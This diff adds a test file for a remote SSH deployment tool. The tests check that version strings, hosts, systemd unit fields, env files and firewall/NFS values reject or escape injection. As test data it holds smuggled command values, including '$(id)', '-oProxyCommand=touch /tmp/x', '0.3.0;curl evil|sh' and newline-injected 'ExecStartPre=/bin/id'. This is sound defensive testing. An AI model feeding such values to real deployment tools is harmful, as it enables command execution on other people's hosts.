@@ -1,0 +1,124 @@
+// Hostile-input tests for the remote (SSH) validation and quoting layer: quotes, $(),
+// backticks, newlines, %, \ and leading dashes must never reach a shell, unit file or argv
+// unescaped.
+
+use "core/bytes"
+use "heap/mem"
+use "std/testing"
+
+fn test_hostile_versions_names_and_repos_rejected() {
+  arena := mem.arena_alloc(0)
+  defer mem.arena_release(arena)
+  testing.expect(valid_version("0.18.1") && valid_version("v1.2.3-rc.1+build.5"), "plain versions")
+  bad: [9]str = ["1.0$(id)", "1.0'x", "1.0`id`", "1.0\nid", "1.0 x", "-1.0", "1.0/../x", "1..0", ""]
+  for v in bad {
+    testing.expect(!valid_version(v), "hostile version rejected")
+  }
+  testing.expect(valid_repo("17robots/desk") && !valid_repo("17robots/desk;id") && !valid_repo("-x/y") && !valid_repo("a/b/c"), "repo pattern")
+  testing.expect(valid_bin_name("desk") && !valid_bin_name("-desk") && !valid_bin_name("de sk") && !valid_bin_name("desk'"), "binary name pattern")
+  testing.expect(build_install_snippet(arena, "17robots/desk", "1.0'; touch /pwned; '", "desk").len == 0, "hostile version builds no snippet")
+  testing.expect(build_install_snippet(arena, "17robots/desk", "1.0", "desk$(id)").len == 0, "hostile bin builds no snippet")
+  e := check_install(arena, "17robots/desk", "$(reboot)", "desk", "repo", "props.version", "bin")
+  testing.expect(bytes.contains(e, "invalid props.version"), "error names the prop")
+}
+
+fn test_ssh_target_rejects_option_injection() {
+  arena := mem.arena_alloc(0)
+  defer mem.arena_release(arena)
+  testing.expect(check_ssh_target(arena, "10.0.0.5", "deploy", "22", "~/.ssh/id", "port").len == 0, "normal target")
+  testing.expect(bytes.contains(check_ssh_target(arena, "-oProxyCommand=touch /tmp/x", "", "", "", "port"), "props.host"), "host starting with -")
+  testing.expect(bytes.contains(check_ssh_target(arena, "h", "-oProxyCommand=x", "", "", "port"), "props.user"), "user starting with -")
+  testing.expect(bytes.contains(check_ssh_target(arena, "h", "a b", "", "", "port"), "props.user"), "user with space")
+  testing.expect(bytes.contains(check_ssh_target(arena, "h", "", "22 -oX", "", "ssh_port"), "props.ssh_port"), "port names its prop")
+  testing.expect(bytes.contains(check_ssh_target(arena, "h\nx", "", "", "", "port"), "props.host"), "host with newline")
+  testing.expect(bytes.contains(check_ssh_target(arena, "h", "", "", "-i", "port"), "props.key"), "key starting with -")
+}
+
+fn test_systemd_quote_word_escapes_specifiers_and_variables() {
+  arena := mem.arena_alloc(0)
+  defer mem.arena_release(arena)
+  testing.expect(bytes.equal(systemd_quote_word(arena, "plain"), "\"plain\""), "plain")
+  testing.expect(bytes.equal(systemd_quote_word(arena, "100%"), "\"100%%\""), "percent")
+  testing.expect(bytes.equal(systemd_quote_word(arena, "$HOME"), "\"$$HOME\""), "dollar")
+  testing.expect(bytes.equal(systemd_quote_word(arena, "a\\b"), "\"a\\\\b\""), "backslash")
+  testing.expect(bytes.equal(systemd_quote_word(arena, "say \"hi\""), "\"say \\\"hi\\\"\""), "double quote")
+  testing.expect(bytes.equal(systemd_quote_word(arena, "it's `id`"), "\"it's `id`\""), "single quote and backtick are literal in systemd")
+  testing.expect(bytes.equal(systemd_escape_specifiers(arena, "50% %n"), "50%% %%n"), "Description specifiers")
+}
+
+fn test_plan_exec_moves_secrets_out_of_unit_and_argv() {
+  arena := mem.arena_alloc(0)
+  defer mem.arena_release(arena)
+  args: [6]str = ["server", "--root-token", "s3cr3t'$(id)", "--state", "/var/lib/dial/vault.db", "--admin-token=adm%1"]
+  envs: [1]str = ["DIAL_TOKEN=dt`id`"]
+  p := plan_exec(arena, "/usr/local/bin/dial", args[..], envs[..], "props")
+  testing.expect(p.error.len == 0, "plan ok")
+  testing.expect(!bytes.contains(p.systemd_line, "s3cr3t") && !bytes.contains(p.shell_line, "s3cr3t"), "root token not in any command line")
+  testing.expect(!bytes.contains(p.systemd_line, "adm%1") && !bytes.contains(p.shell_line, "adm%1"), "--flag=value secrets moved too")
+  testing.expect(bytes.contains(p.systemd_line, "\"--root-token\" ${DAM_SECRET_1}"), "unit references the env var")
+  testing.expect(bytes.contains(p.systemd_line, "--admin-token=${DAM_SECRET_2}"), "inline flag references the env var")
+  testing.expect(bytes.contains(p.shell_line, "'--root-token' \"$DAM_SECRET_1\""), "shell references the env var")
+  env := render_env_file(arena, p.env_entries)
+  testing.expect(bytes.contains(env, "DIAL_TOKEN=\"dt\\`id\\`\"\n"), "backtick escaped in env file")
+  testing.expect(bytes.contains(env, "DAM_SECRET_1=\"s3cr3t'\\$(id)\"\n"), "dollar escaped in env file")
+  testing.expect(bytes.contains(env, "DAM_SECRET_2=\"adm%1\"\n"), "inline secret in env file")
+
+  nl: [2]str = ["--name", "a\nExecStartPre=/bin/touch /pwned"]
+  testing.expect(bytes.contains(plan_exec(arena, "/bin/x", nl[..], envs[..], "props").error, "control characters"), "newline arg rejected")
+  bad_env: [1]str = ["K=v\nExecStartPre=/bin/id"]
+  empty_args: []const str
+  testing.expect(bytes.contains(plan_exec(arena, "/bin/x", empty_args, bad_env[..], "props").error, "newlines"), "newline env value rejected")
+  bad_key: [1]str = ["K X=v"]
+  testing.expect(plan_exec(arena, "/bin/x", empty_args, bad_key[..], "props").error.len > 0, "bad env key rejected")
+}
+
+fn test_remote_spec_checks_name_the_prop() {
+  arena := mem.arena_alloc(0)
+  defer mem.arena_release(arena)
+  empty: []const str
+  spec := ServiceSpec{
+    host: "10.0.0.5",
+    unit_name: "dial",
+    description: "Dial (dial)",
+    tool_repo: "17robots/dial",
+    tool_bin_name: "dial",
+    tool_version: "0.3.0",
+    args: empty,
+    envs: empty,
+    mkdir_paths: empty,
+  }
+  testing.expect(check_remote_spec(arena, &spec).len == 0, "good spec")
+  spec.tool_version = "0.3.0;curl evil|sh"
+  testing.expect(bytes.contains(check_remote_spec(arena, &spec), "props.version"), "hostile version")
+  spec.tool_version = "latest"
+  spec.description = "x\n[Service]\nExecStartPre=/bin/id"
+  testing.expect(bytes.contains(check_remote_spec(arena, &spec), "description"), "newline description")
+  spec.description = "ok"
+  spec.host = "-oProxyCommand=id"
+  testing.expect(bytes.contains(check_remote_spec(arena, &spec), "props.host"), "dash host")
+  spec.host = "h"
+  spec.unit_name = "-x"
+  testing.expect(check_remote_spec(arena, &spec).len == 0 && bytes.equal(sanitize_ident(arena, "-x"), "_x"), "leading dash sanitized away")
+}
+
+fn test_remote_helpers_never_trust_pid_files() {
+  testing.expect(!bytes.contains(RemoteHelpersSh, "/tmp"), "no shared /tmp paths")
+  testing.expect(bytes.contains(RemoteHelpersSh, "RD=/run/dam") && bytes.contains(RemoteHelpersSh, "chmod 700"), "root-owned private run dir")
+  testing.expect(bytes.contains(RemoteHelpersSh, "*[!0-9]*) return 1"), "digits only")
+  testing.expect(bytes.contains(RemoteHelpersSh, "[ \"$P\" -gt 1 ]"), "never PID 0, 1 or negative")
+}
+
+fn test_validators_for_network_values() {
+  testing.expect(valid_iface("eth0.10") && valid_iface("tailscale0") && !valid_iface("eth0\" accept") && !valid_iface("abcdefghijklmnop"), "iface")
+  testing.expect(valid_ipv4_cidr("10.20.0.0/24") && valid_ipv4_cidr("192.168.1.1") && !valid_ipv4_cidr("10.0.0.0/33") && !valid_ipv4_cidr("10.0.0.256/8") && !valid_ipv4_cidr("10.0.0.0/24 accept"), "cidr")
+  testing.expect(valid_port_list("22, 443,2456-2458") && !valid_port_list("22 } accept; {") && !valid_port_list("0") && !valid_port_list("70000") && !valid_port_list("9-1"), "ports")
+  testing.expect(valid_mac("aa:bb:cc:11:22:33") && !valid_mac("aa:bb:cc:11:22:3g"), "mac")
+  testing.expect(valid_dnat_target("10.20.0.21:2456-2458") && !valid_dnat_target("10.20.0.21:1 accept"), "dnat")
+  testing.expect(valid_nfs_path("/srv/nas/media") && !valid_nfs_path("/srv x") && !valid_nfs_path("/srv\n/ *(rw)") && !valid_nfs_path("srv"), "nfs path")
+  testing.expect(valid_nfs_client("10.20.0.0/24") && !valid_nfs_client("10.20.0.0/24(rw) *") && !valid_nfs_client("-x"), "nfs client")
+  testing.expect(valid_nfs_options("rw,sync,no_subtree_check") && !valid_nfs_options("rw) *(rw") && !valid_nfs_options("rw\n/x"), "nfs options")
+  testing.expect(valid_mode("0644") && valid_mode("755") && !valid_mode("0648") && !valid_mode("644; id") && !valid_mode("-R"), "mode")
+  testing.expect(valid_unit_list("network-online.target foo@bar.service") && !valid_unit_list("a\nb") && !valid_unit_list("-x"), "unit list")
+  testing.expect(valid_restart("on-failure") && !valid_restart("always\nExecStartPre=/bin/id"), "restart")
+  testing.expect(!valid_line("ok\\") && !valid_line("a\rb") && valid_line("50% $x `y`"), "one line")
+}
